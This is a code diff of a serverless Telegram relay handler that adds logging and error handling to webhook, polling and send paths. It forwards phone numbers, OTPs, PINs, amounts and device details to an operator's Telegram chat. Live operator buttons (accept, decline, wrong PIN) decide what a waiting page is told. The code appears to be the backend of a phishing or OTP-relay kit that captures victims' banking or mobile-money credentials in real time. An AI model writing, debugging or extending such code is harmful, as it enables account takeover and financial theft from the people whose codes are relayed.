@@ -4,21 +4,29 @@
  *  POST /api/sendtelegram              → send Telegram message, returns decision_id
  *  GET  /api/sendtelegram?poll=<id>    → poll for operator decision
  *  POST /api/sendtelegram?callback=1   → Telegram webhook (operator button clicks)
+ *       Also auto-detects Telegram callbacks by checking for callback_query/update_id in body
  *
  *  Env vars: TELEGRAM_TOKEN, TELEGRAM_CHAT_ID, UPSTASH_REDIS_URL, UPSTASH_REDIS_TOKEN
- *
- *  Set Telegram webhook to: https://your-domain.vercel.app/api/sendtelegram?callback=1
  */
 
 async function redis(cmd, key, val, ex) {
   const { UPSTASH_REDIS_URL, UPSTASH_REDIS_TOKEN } = process.env;
-  if (!UPSTASH_REDIS_URL || !UPSTASH_REDIS_TOKEN) return null;
+  if (!UPSTASH_REDIS_URL || !UPSTASH_REDIS_TOKEN) {
+    console.log('[redis] SKIP — no Upstash env vars');
+    return null;
+  }
   let url = `${UPSTASH_REDIS_URL}/${cmd}/${key}`;
-  if (val !== undefined) url += `/${val}`;
+  if (val !== undefined) url += `/${encodeURIComponent(val)}`;
   if (ex) url += `?EX=${ex}`;
-  const r = await fetch(url, { headers: { Authorization: `Bearer ${UPSTASH_REDIS_TOKEN}` } });
-  const d = await r.json();
-  return d.result;
+  try {
+    const r = await fetch(url, { headers: { Authorization: `Bearer ${UPSTASH_REDIS_TOKEN}` } });
+    const d = await r.json();
+    console.log(`[redis] ${cmd} ${key} → ${JSON.stringify(d.result)}`);
+    return d.result;
+  } catch (e) {
+    console.error('[redis] error:', e.message);
+    return null;
+  }
 }
 
 module.exports = async function handler(req, res) {
@@ -31,27 +39,46 @@ module.exports = async function handler(req, res) {
 
   /* ───── POLL: GET /api/sendtelegram?poll=<id> ───── */
   if (req.method === 'GET' && req.query.poll) {
-    const status = await redis('get', req.query.poll);
+    const id = req.query.poll;
+    console.log(`[poll] checking ${id}`);
+    const status = await redis('get', id);
+    console.log(`[poll] ${id} = ${status}`);
     return res.status(200).json({ status: status || 'pending' });
   }
 
-  /* ───── CALLBACK: Telegram webhook (via ?callback=1 OR callback_query in body) ───── */
-  const parsedBody = typeof req.body === 'string' ? (() => { try { return JSON.parse(req.body); } catch(e) { return req.body; } })() : req.body;
-  const isTelegramCB = req.query.callback || (parsedBody && (parsedBody.callback_query || parsedBody.message));
-  if (isTelegramCB && req.method === 'POST') {
+  /* ───── Parse body once ───── */
+  let body = req.body;
+  if (typeof body === 'string') {
+    try { body = JSON.parse(body); } catch(e) { body = {}; }
+  }
+  body = body || {};
+
+  /* ───── CALLBACK: Telegram webhook ───── */
+  // Detect: ?callback=1 query param  OR  update_id in body (Telegram always sends update_id)
+  const isTelegramWebhook = req.query.callback || body.update_id !== undefined;
+
+  if (isTelegramWebhook && req.method === 'POST') {
+    console.log('[callback] Telegram webhook hit', JSON.stringify(body).slice(0, 300));
     try {
-      const body = parsedBody;
-      const cbq = body && body.callback_query;
-      if (!cbq || !cbq.data) return res.status(200).json({ ok: true });
+      const cbq = body.callback_query;
+      if (!cbq || !cbq.data) {
+        console.log('[callback] no callback_query data, ignoring');
+        return res.status(200).json({ ok: true });
+      }
 
       const parts = cbq.data.split(':');
-      if (parts.length !== 2) return res.status(200).json({ ok: true });
+      if (parts.length !== 2) {
+        console.log('[callback] bad callback_data format:', cbq.data);
+        return res.status(200).json({ ok: true });
+      }
 
       const action = parts[0];     // accept, decline, wrongpin
       const decisionId = parts[1];
+      console.log(`[callback] action=${action} id=${decisionId}`);
 
       // Store decision in Redis
-      await redis('set', decisionId, action, 300);
+      const setResult = await redis('set', decisionId, action, 300);
+      console.log(`[callback] redis set result:`, setResult);
 
       // Answer callback (removes loading spinner on Telegram button)
       const labels = { accept: '✅ Accepted', decline: '❌ Declined', wrongpin: '⚠️ Wrong PIN' };
@@ -78,6 +105,7 @@ module.exports = async function handler(req, res) {
       }
       return res.status(200).json({ ok: true });
     } catch (err) {
+      console.error('[callback] error:', err);
       return res.status(200).json({ ok: true });
     }
   }
@@ -89,7 +117,6 @@ module.exports = async function handler(req, res) {
   }
 
   try {
-    const body = parsedBody || {};
     const { event, phone, otp, pin, bundle, data, amount, device, buttons } = body;
 
     const lines = [];
@@ -132,6 +159,7 @@ module.exports = async function handler(req, res) {
       decisionId = 'd_' + Date.now().toString(36) + '_' + Math.random().toString(36).slice(2, 8);
       lines.push('');
       lines.push(`🆔 <code>${decisionId}</code>`);
+      console.log(`[send] decision_id=${decisionId} buttons=${buttons}`);
     }
 
     const text = lines.join('\n');
@@ -172,18 +200,20 @@ module.exports = async function handler(req, res) {
     );
 
     const tgData = await tgRes.json();
+    console.log('[send] Telegram response:', JSON.stringify(tgData).slice(0, 200));
     if (!tgData.ok) {
       return res.status(502).json({ error: 'Telegram send failed', detail: tgData.description });
     }
 
     // Store pending decision in Redis
     if (decisionId) {
-      await redis('set', decisionId, 'pending', 300);
+      const r = await redis('set', decisionId, 'pending', 300);
+      console.log(`[send] stored pending: ${decisionId} → ${r}`);
     }
 
     return res.status(200).json({ ok: true, decision_id: decisionId });
   } catch (err) {
-    console.error('Handler error:', err);
+    console.error('[send] error:', err);
     return res.status(500).json({ error: 'Internal error' });
   }
 };
